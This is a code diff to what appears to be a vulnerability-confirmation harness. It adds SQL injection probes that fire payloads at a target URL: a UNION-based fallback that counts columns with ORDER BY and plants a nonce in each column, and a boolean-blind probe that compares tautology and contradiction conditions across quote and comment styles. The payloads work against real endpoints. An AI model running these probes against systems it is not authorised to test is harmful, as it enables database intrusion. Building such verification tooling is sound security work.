@@ -133,11 +133,77 @@ def sqli_probe(url: str, param: str | None = None) -> V.Probe:
                 body = fire(tmpl)
                 if f"~{nonce}~" in body or re.search(rf"~{nonce}~", body):
                     return V.db_readback(True, f"DB echoed attacker nonce ~{nonce}~ via error-based injection")
+            # UNION-based fallback: some sinks (e.g. a search endpoint) never echo an error, so the
+            # value must come back in a UNION'd row. For each injection CONTEXT that actually breaks the
+            # query, find the column count via ORDER BY, then place the nonce in each column position
+            # (NULLs elsewhere, so a typed column can't reject it). Bounded, stops on first hit; the
+            # nonce is attacker-chosen so the control can never reproduce it.
+            def _errish(b: str) -> bool:
+                return (not b) or b.strip() == "" or bool(re.search(r'"code"\s*:\s*[45]\d\d', b))
+            for q in ("'", "%'", "')", "%')", "\"", ")"):
+                if not _errish(fire("zzz" + q)):             # the bare break doesn't error -> not injectable here
+                    continue
+                for cmt in ("-- -", "#", "-- "):
+                    if _errish(fire(f"zzz{q} ORDER BY 1{cmt}")):   # comment doesn't neutralise the tail -> wrong style
+                        continue
+                    n = 1
+                    while n < 30 and not _errish(fire(f"zzz{q} ORDER BY {n + 1}{cmt}")):
+                        n += 1
+                    if n >= 30:                               # ORDER BY never errored -> not really injecting
+                        continue
+                    for pos in range(n):
+                        cols = ",".join(expr if i == pos else "NULL" for i in range(n))
+                        if f"~{nonce}~" in fire(f"-1{q} UNION SELECT {cols}{cmt}"):
+                            return V.db_readback(True, f"DB echoed attacker nonce ~{nonce}~ via "
+                                                       f"UNION-based injection ({n} columns, position {pos})")
             return V.db_readback(False)
         # control: benign value, no SQL metacharacters -> DB must not echo any nonce
         body = fire("1")
         leaked = bool(re.search(r"~[0-9A-F]{8}~", body))
         return V.db_readback(leaked, "control benign value")
+
+    return probe
+
+
+def sqli_blind_probe(url: str, param: str | None = None) -> V.Probe:
+    """BOOLEAN-BLIND SQLi: when the sink neither errors nor reflects data (e.g. a search whose rows are
+    ORM-mapped, hiding a UNION), prove injection with an attacker-CONTROLLED boolean. A tautology
+    (`' OR 'n'='n'`) forces the base query true (rows appear); a contradiction (`' OR 'n'='xn'`) forces
+    it false (no rows). The attacker chose both conditions and knows their truth a priori, so this is
+    attacker-established (db_readback); the referee confirms only when the tautology yields rows and the
+    contradiction stays silent -- a non-injectable endpoint produces neither."""
+    sp = urllib.parse.urlsplit(url)
+    params = urllib.parse.parse_qs(sp.query)
+    param = param or (list(params)[0] if params else "id")
+    base = f"{sp.scheme}://{sp.netloc}{sp.path}"
+
+    def fire(value: str) -> str:
+        q = urllib.parse.urlencode({param: value})
+        return _curl(["--max-time", "15", f"{base}?{q}"], timeout=20)
+
+    def has_rows(b: str) -> bool:
+        return bool(re.search(r'"result"\s*:\s*\[\s*[^\]\s]', b or "")) or bool(re.search(r'\[\s*\{', b or ""))
+
+    # discover an injectable boolean context at build time (so both referee runs use the same one)
+    ctx = None
+    for q in ("'", "%'", "')", "%')", "\"", ")"):
+        for cmt in ("-- -", "#", "-- "):
+            na = uuid.uuid4().hex[:8]
+            if has_rows(fire(f"zzz{q} OR '{na}'='{na}'{cmt}")) and not has_rows(fire(f"zzz{q} OR '{na}'='x{na}'{cmt}")):
+                ctx = (q, cmt)
+                break
+        if ctx:
+            break
+
+    def probe(is_exploit: bool) -> V.Signal:
+        if ctx is None:
+            return V.db_readback(False, "no injectable boolean context found")
+        q, cmt = ctx
+        na = uuid.uuid4().hex[:8]
+        cond = f"'{na}'='{na}'" if is_exploit else f"'{na}'='x{na}'"   # attacker-chosen true vs false
+        fired = has_rows(fire(f"zzz{q} OR {cond}{cmt}"))
+        return V.db_readback(fired, f"boolean-blind {'tautology' if is_exploit else 'contradiction'} "
+                                    f"-> rows={fired} (context {q!r} {cmt!r})")
 
     return probe
 
